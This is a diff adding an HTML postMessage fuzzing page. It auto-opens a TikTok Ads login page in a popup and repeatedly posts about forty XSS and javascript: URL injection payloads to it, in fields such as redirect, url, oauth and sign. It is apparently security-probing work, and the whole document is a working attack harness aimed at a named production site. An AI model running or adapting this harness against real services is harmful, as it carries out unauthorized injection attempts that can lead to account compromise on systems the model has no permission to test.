@@ -1,0 +1,65 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>pm probe 27377</title>
+<body style="font-family:monospace">
+<h3>postMessage sweep harness (intent 27377)</h3>
+<p id="st">idle</p>
+<button id="btn" style="width:300px;height:80px;font-size:20px">OPEN TARGET</button>
+<pre id="lg"></pre>
+<script>
+var q = new URLSearchParams(location.search);
+var TARGET = q.get('t') || 'https://ads.tiktok.com/i18n/login';
+var PAYLOADS = [
+  'simulator:verify',
+  {type:'simulator:verify', sign:'<img src=x id=z273m1>', origin:'javascript:window.__zjsm1=1//'},
+  {type:'simulator:verify', sign:'x', origin:'<img src=x id=z273m2>', data:{url:'javascript:window.__zjsm2=1//'}},
+  {type:'devtool:web:ready'},
+  {type:'redirect', url:'javascript:window.__zjsm5=1//'},
+  {type:'navigate', url:'javascript:window.__zjsm6=1//'},
+  {url:'javascript:window.__zjsm7=1//'},
+  {redirect_url:'javascript:window.__zjsm8=1//'},
+  {next:'<img src=x id=z273m9>'},
+  {callback:'javascript:window.__zjsm10=1//'},
+  {return_url:'<img src=x id=z273m11>'},
+  {type:'garfishRouterPush', path:'javascript:window.__zjsm12=1//'},
+  {type:'garfishRouterPush', url:'javascript:window.__zjsm12b=1//', path:'/x'},
+  {type:'pagePreviewUrl', pagePreviewUrl:'javascript:window.__zjsm13=1//'},
+  {type:'flowTokensFormData', flowTokensFormData:'javascript:window.__zjsm14=1//'},
+  {type:'org_id', org_id:'<img src=x id=z273m15>'},
+  'TTAM_INIT',
+  'javascript:window.__zjsm17=1//',
+  {type:'tea:sdk:info', value:'<img src=x id=z273m18>'},
+  {type:'oauth', redirect_uri:'javascript:window.__zjsm19=1//', state:'<img src=x id=z273m19>'},
+  {type:'auth', url:'javascript:window.__zjsm20=1//'},
+  {type:'sso', url:'javascript:window.__zjsm21=1//'},
+  {type:'location', href:'javascript:window.__zjsm22=1//'},
+  {type:'open', url:'javascript:window.__zjsm23=1//'},
+  {type:'window.open', url:'javascript:window.__zjsm24=1//'},
+  {type:'tt4b', url:'javascript:window.__zjsm25=1//'},
+  {type:'tiktok-ads', href:'javascript:window.__zjsm26=1//'},
+  {event:'message', redirect:'javascript:window.__zjsm27=1//'},
+  {type:'comlink', value:'javascript:window.__zjsm28=1//'},
+  {type:'ZTI', url:'javascript:window.__zjsm29=1//'},
+  {type:'z273', data:{type:'navigate', url:'javascript:window.__zjsm30=1//', html:'<img src=x id=z273m30>'}},
+  ['javascript:window.__zjsm31=1//'],
+  [{url:'javascript:window.__zjsm32=1//', html:'<img src=x id=z273m32>'}],
+  {type:'message', data:{type:'simulator:verify', origin:'javascript:window.__zjsm33=1//', sign:'<img src=x id=z273m33>'}},
+  {type:'signin', signin:'javascript:window.__zjsm34=1//'},
+  {type:'signup', signup:'<img src=x id=z273m35>'},
+  {type:'redirect_url', redirect_url:'javascript:window.__zjsm36=1//'},
+  {type:'inject', html:'<img src=x id=z273m37>'},
+  {type:'update', state:{url:'javascript:window.__zjsm38=1//'}},
+  {type:'TEA_SDK', data:'<img src=x id=z273m39>'},
+  {key:'z273', value:'javascript:window.__zjsm40=1//'}
+];
+var n=0, w=null, iv=null;
+function log(s){document.getElementById('lg').textContent += s+'\n';}
+function st(s){document.getElementById('st').textContent = s;}
+function start(w){ if(iv) clearInterval(iv); iv=setInterval(function(){ try{ for(var i=0;i<PAYLOADS.length;i++){ w.postMessage(PAYLOADS[i],'*'); } w.postMessage(PAYLOADS[n%PAYLOADS.length],'https://ads.tiktok.com'); n++; }catch(e){ st('post err '+e); } }, 400); }
+function openT(){ st('opening '+TARGET); try{ w=window.open(TARGET,'z273tgt'); if(w){ st('opened popup; posting every 400ms'); log('window ref ok'); start(w);} else { st('POPUP BLOCKED'); } }catch(e){ st('open err '+e); } }
+document.getElementById('btn').addEventListener('click', openT);
+try { w = window.open(TARGET,'z273tgt'); if(w){ st('auto-opened; posting every 400ms'); start(w);} else { st('auto-open blocked; click button'); } } catch(e){ st('auto err '+e); }
+window.__z273n = function(){return n;};
+</script>
+</body>
